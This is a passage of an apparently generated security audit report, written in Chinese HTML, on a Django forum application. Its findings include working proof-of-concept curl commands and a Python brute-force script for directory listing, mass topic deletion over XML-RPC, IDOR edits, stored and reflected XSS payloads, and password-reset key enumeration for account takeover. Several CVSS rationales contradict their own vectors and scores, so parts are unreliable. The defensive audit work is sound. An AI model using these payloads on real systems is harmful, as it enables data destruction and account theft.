+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 URL 路径 /ymedia/<path> 直接映射到磁盘 MEDIA_ROOT，攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（urls.py:61 `{'document_root': settings.MEDIA_ROOT, 'show_indexes': True}`（django.views.static.serve 开启目录索引））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：urls.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 urls.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>DEBUG=True 的错误页面（urls.py）直接展示源码片段、settings 配置（含 SECRET_KEY）、中间件链和堆栈跟踪</td></tr><tr><td><b>I</b></td><td>该漏洞不直接导致数据被篡改</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 未授权可枚举 media 目录下所有文件并且直接下载（包括上传附件、主题源文本），为后续信息泄露/内容窃取提供入口；亦可作为指纹/敏感文件探测的基础</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：无（匿名）。
+
+```bash
+curl -s 'http://192.168.229.128:8001/ymedia/'            # → 200，目录索引
+curl -s 'http://192.168.229.128:8001/ymedia/ydata/'      # → 200，列出 topics/
+curl -s 'http://192.168.229.128:8001/ymedia/ydata/topics/'
+```
+
+预期/已观察：HTML 标题 `Index of /`，列出 robots.txt、bbs/、themes/、images/、js/、1g1gasset/、ydata/；再进一级列出 ydata/topics/。攻击者只需拼接文件名即可直接下载文件。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET）交叉验证] GET /ymedia/ → 200，HTML 标题 `Index of /`，列出 robots.txt、bbs/、themes/、images/、js/、1g1gasset/、ydata/；GET /ymedia/ydata/ → 200，标题 `Index of ydata/`，列出 topics/；GET /ymedia/ydata/topics/ → 200，标题 `Index of ydata/topics/`；GET /ymedia/ydata/attachments/ → 404 且报错路径 `/app/ylinux/ymedia/ydata/attachments`（该子目录尚未创建）。</div>
+          <div class="screenshot"><img src="probe/ymedia_directory_index.txt" alt="http_probe 捕获的 Index of / 目录索引页" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/ymedia_directory_index.txt</p>'"><p>http_probe 捕获的 Index of / 目录索引页</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 生产环境应 DEBUG=False 并移除 urls.py 中 django.views.static.serve 的 show_indexes=True 配置，改为由前端 reverse proxy（nginx）只暴露静态资源目录且关闭 autoindex；上传目录应该放在不可直接通过 URL 访问的位置，下载统一走带权限校验的视图</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-007</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>XML-RPC 接口仅做认证缺少授权：任意注册用户可删除全站主题/修改他人主题</h3>
+          <p class="summary">XML-RPC 公开接口（settings.py:164 注册，urls.py:47 挂载 /xmlrpc/）的所有写方法只调用 has_auth(user, passwd) 做身份验证，但完全缺少授权/对象归属校验：delete_all_topic() 只要传任何一对有效凭证就能删掉全站 Topic（不要求管理员），delete_topic(id,…) 与 edit_topic(postid,…) 也只要登录就能删除/修改别人的主题。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:L</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 XML-RPC 请求参数 user/passwd/postid/struct（urls.py:47 挂载的 /xmlrpc/，settings.py:164 注册的方法表），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（lib/ylinux_xmlrpc.py:60-67（delete_all_topic 仅做认证不查权限，直接 Topic.objects.all().delete()）；lib/ylinux_xmlrpc.py:168-182（edit_topic 不校验主题归属）；lib/ylinux_xmlrpc.py:47-56（delete_topic 同上））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：lib/ylinux_xmlrpc.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 lib/ylinux_xmlrpc.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权删除操作（lib/ylinux_xmlrpc.py:60-67（delete_all_topic 仅做认证不查权限，直接 Topic.objects.all().delete()）；lib/ylinux_xmlrpc.py:168-182（edit_topic 不校验主题归属）；lib/ylinux_xmlrpc.py:47-56（delete_topic 同上））可销毁其他用户或全站的数据，且不可逆</td></tr><tr><td><b>A</b></td><td>批量删除操作（lib/ylinux_xmlrpc.py:60-67（delete_all_topic 仅做认证不查权限，直接 Topic.objects.all().delete()）；lib/ylinux_xmlrpc.py:168-182（edit_topic 不校验主题归属）；lib/ylinux_xmlrpc.py:47-56（delete_topic 同上））可导致大量数据丢失，服务功能部分不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意注册用户可以一次性删除全站所有主题（delete_all_topic），或自由修改/删除不属于自己的主题（edit_topic/delete_topic）——整站内容破坏与数据篡改（I:H，A:H）</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：一个普通权限的账号 <USER>/<PASSWORD>（任意注册用户即可，无需任何管理权限）。
+
+```bash
+curl -s -X POST http://192.168.229.128:8001/xmlrpc/ \
+  -H 'Content-Type: text/xml' \
+  --data '<?xml version="1.0"?>
+<methodCall><methodName>delete_all_topic</methodName><params>
+<string>USER</string><string>PASSWORD</string>
+</params></methodCall>'
+# 预期：<boolean>1</boolean>，数据库 Topic 表被整表删除
+
+# 篡改/删除他人主题（postid 任意，不校验归属）
+curl -s -X POST http://192.168.229.128:8001/xmlrpc/ \
+  -H 'Content-Type: text/xml' \
+  --data '<?xml version="1.0"?>
+<methodCall><methodName>metaWeblog.editPost</methodName><params>
+<string>1</string><string>USER</string><string>PASSWORD</string>
+<struct><member><name>title</name><value><string>pwned</string></value></member>
+<member><name>description</name><value><string>deface</string></value></member></struct>
+<boolean>1</boolean></params></methodCall>'
+```
+
+注意：这是一项破坏性操作，请仅在实验环境执行。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] http_probe GET /xmlrpc/ → 200（确认 django_xmlrpc 视图已挂载且可匿名访问；GET 会渲染 xmlrpc_get.html 方法列表页，说明 XMLRPC_METHODS 已加载）。代码确认 delete_all_topic 在 settings.py:166 注册，仅受 has_auth（只调用 authenticate 返回布尔）保护，不存在任何 has_perm/is_superuser 判断。未提交 XML-RPC POST（属写操作，被禁止），因此仅完成代码与路由层核对。</div>
+          <div class="screenshot"><img src="probe/xmlrpc_endpoint.txt" alt="GET /xmlrpc/ 返回 200 的 XML-RPC 服务页面（证据文本）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/xmlrpc_endpoint.txt</p>'"><p>GET /xmlrpc/ 返回 200 的 XML-RPC 服务页面（证据文本）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 对每个 XML-RPC 方法单独做角色/对象授权：delete_all_topic 应要求 is_superuser（或直接删除该接口）；edit_topic/delete_topic 应校验 topic.user == authenticated_user 或用户拥有对应 moderation 权限；把 has_auth() 改成返回 User 对象（而不是布尔），供后续对象级权限判断；建议关闭 /xmlrpc/ 或限制访问来源 IP</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>wiki.editPostAJAX 缺失归属校验，任意登录用户可修改他人评论（IDOR）</h3>
+          <p class="summary">wiki.editPostAJAX 只加了 @login_required，没有任何归属/权限校验：只要知道 postID（全局自增整数，任意帖子的 ID 都能从页面上看到）就能提交 POST 模型直接把任意他人的帖子正文改成任意内容。对比同一文件里的 edit_topic()（line 217，有 topic.user != request.user 判定）、del_post()（line 277）、manage_topic()（line 242），可见是漏掉的检查。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 URL 路径参数 postID（app/wiki/urls.py:54 r'^post/(?P<postID>\d+)/editAJAX/$'）与 POST 字段 body，攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/wiki/views.py:449-460（editPostAJAX 缺失 post.user == request.user 校验就 post.body = post_body; post.save()））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/wiki/views.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/wiki/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权编辑（app/wiki/views.py:449-460（editPostAJAX 缺失 post.user == request.user 校验就 post.body = post_body; post.save()））可篡改他人发布的内容，破坏数据可信度</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可修改任意他人帖子与主题的内容（写存储型 XSS payload、篡改讨论记录、抹黑他人发言），并连带影响 topic.last_post / catalog.last_post 统计</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：一个任意已注册账号 <USER>/<PASSWORD>（受害者帖子的 postID 已知，全局自增整数，可从 /wiki/topic/<id>/ 页面枚举）。
+
+```bash
+# 1. 登录拿会话
+curl -c c.txt -X POST http://192.168.229.128:8001/account/login/ \
+  -d 'username=<USER>&password=<PASSWORD>'
+
+# 2. 以自己身份修改任意他人 post（postID 不校验归属）
+curl -b c.txt -X POST http://192.168.229.128:8001/wiki/post/2/editAJAX/ \
+  --data-urlencode 'body=<img src=x onerror=alert(document.domain)>恶意篡改内容'
+```
+
+预期：返回 wiki/editPostAJAX.html 的 POST 分支（包含修改后的 post.body_html），数据库中该帖子已被替换。
+
+同样地，管理/编辑主题接口参照对比：edit_topic() 在第 217 行有 `if topic.user != request.user: return HttpResponseForbidden(...)` 校验，而 editPostAJAX() 没有。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] http_probe GET /wiki/post/1/editAJAX/ → 302 到 `http://192.168.229.128:8001/account/login/?next=/wiki/post/1/editAJAX/`，确认路由存在且由 login_required 保护（即无权限检查，只验登录）。代码确认 editPostAJAX 内无 post.user == request.user 判定（对比 edit_topic/del_post/manage_topic 均有）。未提交 POST 写操作验证。</div>
+          <div class="screenshot"><img src="probe/wiki_editPostAJAX_route.txt" alt="http_probe 返回的 302 重定向到登录页（证明该路由存在且仅受 login_required 保护）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/wiki_editPostAJAX_route.txt</p>'"><p>http_probe 返回的 302 重定向到登录页（证明该路由存在且仅受 login_required 保护）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 editPostAJAX() 中加入与其他函数一致的归属检查：if post.user != request.user and not request.user.has_perm('ydata.edit_post'): return HttpResponseForbidden(...)；并限制为 POST 方法；统一将所有对象编辑接口的归属校验抽成公用检查函数</div>
+        </div>
+        <div class="card" data-severity="none" data-category="file_handling" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#6b7280">NONE (0.0)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>附件上传不校验扩展名/类型且直接写入可静态访问目录，可上传 HTML 实现同源存储型 XSS</h3>
+          <p class="summary">ydata.upload_single_file 将客户端上传文件的原始名字（f.name）直接拼进磁盘路径，既未做扩展名/MIME 白名单也未用 os.path.basename 清洗，并明文写入 settings.MEDIA_ROOT（/ymedia/，由 django.views.static.serve 且 show_indexes=True 提供静态服务）。上传的 .html/.svg 文件因此以 text/html 同源展示，形成存储型 XSS；同时未做扩展名限制使文件上传成为任意内容炑入点。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 0.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 multipart 上传文件的 f.name 与内容（request.FILES['single_file']），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/ydata/views.py:78-84（直接用原始上传文件名拼路径并明文写入 MEDIA_ROOT/ymal 下可公开访问目录，无扩展名/类型白名单））</td></tr><tr><td><b>PR</b></td><td>需要普通用户凭证：需要一个已登录账号（ydata.upload_single_file 有 @login_required）；上传后需知道文件名（可用 /ymedia/ydata/attachments/ 目录索引或 URL 猜测），任何已注册用户均可利用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/ydata/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>该漏洞不直接导致数据被篡改</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可上传 HTML/SVG/JS 文件并在站点同源下直接访问（/ymedia/ydata/attachments/<文件名>），形成存储型 XSS：受害者点击链接后脚本在 ylinux.org 域下执行，可窃取会话/以受害者身份操作；上传目录无索引保护（已开启 show_indexes，可被枚举发现）</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：任意已登录账号 <USER>/<PASSWORD>。
+
+```bash
+# 1) 登录
+curl -c c.txt -X POST http://192.168.229.128:8001/account/login/ \
+  -d 'username=<USER>&password=<PASSWORD>'
+
+# 2) 上传一个 .html 附件（表单字段名必须为 single_file）
+printf '<script>alert(document.domain)</script>' > x.html
+curl -b c.txt -X POST 'http://192.168.229.128:8001/ydata/uploadsf/999/' \
+  -F 'single_file=@x.html'
+
+# 3) 访问同源下的静态地址（MEDIA_URL + ATTACHMENT_UPLOAD_TO + 文件名）
+curl -s 'http://192.168.229.128:8001/ymedia/ydata/attachments/999-<UID>-x.html'
+```
+
+预期：文件以 text/html 直接返回，脚本在站点域名下执行。
+
+补充（路径穿越）：代码直接使用 multipart 里的原始文件名 f.name 拼路径（未 os.path.basename，未过滤 ../），若目标子目录已存在则可写出到 MEDIA_ROOT 之外。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] 代码确认 upload_single_file 仅检查 @login_required 与大小上限（ydata/views.py:41），未对 f.name 做任何扩展名/MIME/路径清洗即写入 MEDIA_ROOT（settings.py:74 MEDIA_ROOT = PROJECT_ROOT+'/ymedia/'，ydata_settings.ATTACHMENT_UPLOAD_TO='ydata/attachments'）。http_probe 已确认 /ymedia/ 开启了 show_indexes 目录索引（既存 XSS 同源可达）；/ymedia/ydata/attachments/ 目前 404（目录尚未创建）。未执行上传（写操作被禁止）。</div>
+          <div class="screenshot"><img src="probe/ymedia_directory_index.txt" alt="已确认 /ymedia/ 为可浏览的 MEDIA_ROOT 目录索引（同源静态服务）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/ymedia_directory_index.txt</p>'"><p>已确认 /ymedia/ 为可浏览的 MEDIA_ROOT 目录索引（同源静态服务）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 上传时丢弃客户端文件名（仅用服务端生成的随机名 + 白名单扩展名），用 os.path.basename 并过滤 ../；白名单限定扩展名/MIME，并对图片做重编码；将上传目录移出 web-root（通过带 Content-Disposition: attachment 与 X-Content-Type-Options: nosniff 的下载视图提供）</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>/lab/update_post_profile 等调试维护视图无任何鉴权，匿名可触发全表写入与拒绝服务</h3>
+          <p class="summary">ylab 应用被加入 INSTALLED_APPS 且 UR L 挂载在 /lab/，其视图完全没有登录/权限装饰器：update_post_profile(req) 遍历全库 Post 并逐条 save()（匿名 GET 即可批量改写全部帖子的 touser/updated）；upload_single_file(req) 也无需登录。这些是一次性调试/维护代码，却已在生产 URL 中暴露。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 匿名 HTTP GET 请求 /lab/update_post_profile（app/ylab/urls.py:8），攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/ylab/views.py:37-48（无任何认证/授权装饰器的全表更新视图，且 GET 可触发））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/ylab/views.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/ylab/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>该漏洞不直接导致机密数据泄露</td></tr><tr><td><b>I</b></td><td>越权操作（app/ylab/views.py:37-48（无任何认证/授权装饰器的全表更新视图，且 GET 可触发））可修改不属于当前用户的数据</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名用户可无限次触发对 Post 全表的遍历+写入：造成数据库写放大与 CPU 消耗（拒绝服务）；同时无条件把所有人的 post.touser 与 post.updated 重写（数据完整性破坏）</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：无（匿名即可）。
+
+```bash
+# 路由存在校验（低风险）：/lab/uploadsf 无需登录返回 200
+curl -i http://192.168.229.128:8001/lab/uploadsf
+# -> 200 Just for POST test!
+
+# 触发无鉴权写库/拒绝服务（建议仅在实验环境执行一次）
+curl -i http://192.168.229.128:8001/lab/update_post_profile
+# -> 200 更新 posts 完成!
+```
+
+预期：无需任何 Cookie/权限即返回“更新 posts 完成!”，且数据库中所有 Post 的 updated/touser 被重写。重复请求可造成持续负载。
+
+注：本次审计的 http_probe 工具对含状态变更语义的路径（/lab/update_post_profile）自动拒绝探测，因此未实际运行此 GET。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] http_probe GET /lab/uploadsf → 200，响应体为 `Just for POST test!`（app/ylab/views.py:28），证明 /lab/ 下的 ylab 视图已挂载且不需登录即可进入业务逻辑。GET /lab/time → 200，返回 `datetime.datetime(...)` 加脚本片段，同样无鉴权。针对 /lab/update_post_profile 的探测被工具的状态变更保护规则拦下（未实际执行），但同一 urls.py 中同层路由与同文件视图结构已证实。</div>
+          <div class="screenshot"><img src="probe/lab_uploadsf_unauth.txt" alt="GET /lab/uploadsf 返回 200 的响应正文（其同文件 update_post_profile 同样无鉴权）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/lab_uploadsf_unauth.txt</p>'"><p>GET /lab/uploadsf 返回 200 的响应正文（其同文件 update_post_profile 同样无鉴权）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 删除调试/一次性维护视图及其 URL 路由（app/ylab 整个 app 应从 INSTALLED_APPS 中去掉）；若必须保留，加上 @login_required + @permission_required('is_superuser') 并限制为 POST + 管理后台内使用</div>
+        </div>
+        <div class="card" data-severity="high" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码重置/激活 Key 仅 5 位十六进制盐派生、可离线枚举，可接管任意账户</h3>
+          <p class="summary">密码重置凭证（Register.activation_key）由 sha1(salt+email) 生成，而 salt 只有 5 个十六进制字符（sha_constructor(str(random.random())).hexdigest()[:5]），密钥空间仅 16^5 ≈ 10^6 且完全由攻击者已知的 email 确定性派生，可离线枚举。password_reset 视图只用 Register.objects.get(activation_key=key) 查到记录即允许设置新密码（无过期时间、无次数限制、无邮件确认），因此知道受害人邮箱即可接管任意账户（含管理员）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>攻击向量来自网络：输入源为 victim email（公开）+ URL 路径 key，攻击者可通过 HTTP 请求远程触发</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/account/models.py:364-367（activation_key 仅由 5 位十六进制盐 + 邮件的 SHA1 派生）与 app/account/views.py:205-219（直接按 key 查到 Register 就改密码，无过期/无二次验证））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/account/models.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/account/models.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>弱密码哈希（app/account/models.py:364-367（activation_key 仅由 5 位十六进制盐 + 邮件的 SHA1 派生）与 app/account/views.py:205-219（直接按 key 查到 Register 就改密码，无过期/无二次验证））使攻击者在获取数据库后可离线暴力破解用户密码</td></tr><tr><td><b>I</b></td><td>该漏洞不直接导致数据被篡改</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 知道受害者邮箱的攻击者可在几分钟内离线枚举出重置 Key 并重置任意用户口令（包括管理员），完全接管账户；且 Key 无过期时间</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：只知道受害者邮箱（公开可猜或可枚举），无需任何账号。
+
+```python
+# 离线枚举：盐空间仅 16^5 = 1,048,576
+import hashlib, urllib2
+email = b'victim@example.com'
+for i in range(16**5):
+    salt = '%05x' % i          # 盐只是 5 个十六进制字符
+    key = hashlib.sha1(salt.encode() + email).hexdigest()
+    url = 'http://192.168.229.128:8001/account/password/reset/%s/' % key
+    try:
+        r = urllib2.urlopen(url)
+        if r.code == 200:      # 403 = key 不存在；200 = 命中
+            print('FOUND', salt, key); break
+    except urllib2.HTTPError:
+        pass                    # 403 则继续
+```
+
+命中后向同一 URL POST 新口令：
+```bash
+curl -b c.txt -X POST 'http://192.168.229.128:8001/account/password/reset/<KEY>/' \
+  -d 'new_password1=<NEWPASS>&new_password2=<NEWPASS>'
+```
+
+预期：返回 PASSWORD_RESET_DONE 页面，受害者口令被改为 <NEWPASS>。
+
+附加：盐的随机源是 str(random.random())（Mersenne Twister，非 SystemRandom），进一步可预测。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] 代码确认 RegisterManager.create_profile() 与 Register.reset_activation_key() 均用 salt = sha_constructor(str(random.random())).hexdigest()[:5]，activation_key = sha_constructor(salt+email).hexdigest()，Register 模型（models.py:389-396）只有 email / activation_key / updated，无过期字段；password_reset 视图查到 Register 后就构造 SetPasswordForm 并 form.save()。http_probe 侧证：GET /account/password/reset/<任意key>/ 返回 403 且回显 key（证明该路由与 Register 查询分支可达）；GET /account/password/reset/ALREADY_ACTIVATED/ → 403。未执行真实枚举（会触及他人账户数据）。</div>
+          <div class="screenshot"><img src="probe/account_password_reset_key_xss.txt" alt="http_probe 确认 /account/password/reset/<key>/ 路由可达且按 key 查询 Register" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/account_password_reset_key_xss.txt</p>'"><p>http_probe 确认 /account/password/reset/<key>/ 路由可达且按 key 查询 Register</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 将激活/重置 key 改为高熵不可预测值（os.urandom(16) / secrets.token_urlsafe，用 HMAC 或随机 token 而非 sha1(salt+email)）；把 key 字符集约束为 ^[a-f0-9]{40}$；给 Register 增加 created/expiry 字段并强制短期过期（如 1 小时）、一用失效、重置成功后 flush 该用户全部会话</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>/lab/uploadsf 无鉴权将上传文件名未转义拼入 HTML/JS，造成 XSS</h3>
+          <p class="summary">ylab.upload_single_file（挂载于 /lab/uploadsf，无任何认证装饰器）把用户上传的文件名 attachment.name 用 %s 直接拼进 HTML（<a> 文本）和 <script> 块后返回 HttpResponse，既未 HTML 转义也未做 JS 字符串转义，文件名里带引号/尖括号即可注入标记与脚本。同类的 ydata.upload_single_file（app/ydata/views.py:91）亦同样拼接 attachment.name。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Web 应用暴露在网络端口，攻击者可远程发送请求触发此漏洞</td></tr><tr><td><b>AC</b></td><td>攻击无需特殊条件，发送标准 HTTP 请求即可触发（app/ylab/views.py:32-34（attachment.name 未转义直接拼进 HTML/JS 字串后返回 HttpResponse））</td></tr><tr><td><b>PR</b></td><td>无需任何身份认证：app/ylab/views.py 中的函数没有 @login_required 装饰器，也没有 is_authenticated() 检查，匿名用户可直接调用</td></tr><tr><td><b>UI</b></td><td>攻击者独立发送请求即可完成利用，无需受害者参与任何操作</td></tr><tr><td><b>S</b></td><td>漏洞仅影响 app/ylab/views.py 自身，不会波及操作系统或其他服务</td></tr><tr><td><b>C</b></td><td>XSS 可在受害者浏览器中通过 document.cookie 窃取 Session ID，或通过 fetch 窃取页面上的敏感内容</td></tr><tr><td><b>I</b></td><td>反射型 XSS 可在受害者浏览器中执行有限操作（如表单提交），但效果限于单次会话</td></tr><tr><td><b>A</b></td><td>该漏洞不直接影响服务的可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 反射型/存储型 XSS（无认证）：受害者打开精心构造的 multipart 表单页面（或 CSRF 攻击页）即可在站点源下执行任意 JS；也可通过构造文件名注入 JS 代码到响应的 <script> 上下文中</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：无（匿名）。
+
+```bash
+# 1) 先确认路由无需登录存在
+curl -i http://192.168.229.128:8001/lab/uploadsf   # 200 Just for POST test!
+
+# 2) 构造恶意文件名（需要同时逃出 HTML 属性与 <script> 字符串上下文）
+printf 'x' > 'pwn";</script><script>alert(document.domain)</script><script x="a.png'
+
+curl -i -X POST http://192.168.229.128:8001/lab/uploadsf \
+  -F 'any=@"pwn";</script><script>alert(document.domain)</script><script x="a.png";filename="pwn\";</script><script>alert(document.domain)</script><script x=\"a.png"'
+```
+
+预期：HTTP 200，响应体 `<script type="text/javascript">window.parent.AfterSubmit(<span><a href="/ydata/attachement/3">…</a>…</span>);</script>` 中文件名未做任何 escape，尖括号闭合 <script> 后新增的 <script> 被执行。即使文件名只插入引号，已能破坏 JS 语法并在部分浏览器下造成执行。
+
+注：此 HTTP 请求是 POST，本次审计工具只允许只读 GET，故未实际执行上传。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 只读 http_probe 交叉验证] http_probe GET /lab/uploadsf → 200，响应体 `Just for POST test!`，确认该视图已挂载、无需登录即可进入函数（无 login_required，见 app/ylab/views.py:24）。代码确认第 31-34 行 attachment.name 未转义直接拼接进 HTML/JS。因工具限制只能发 GET，未能发送 multipart 上传。</div>
+          <div class="screenshot"><img src="probe/lab_uploadsf_unauth.txt" alt="GET /lab/uploadsf 返回 200（视图无需登录即可进入）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: probe/lab_uploadsf_unauth.txt</p>'"><p>GET /lab/uploadsf 返回 200（视图无需登录即可进入）</p></div>
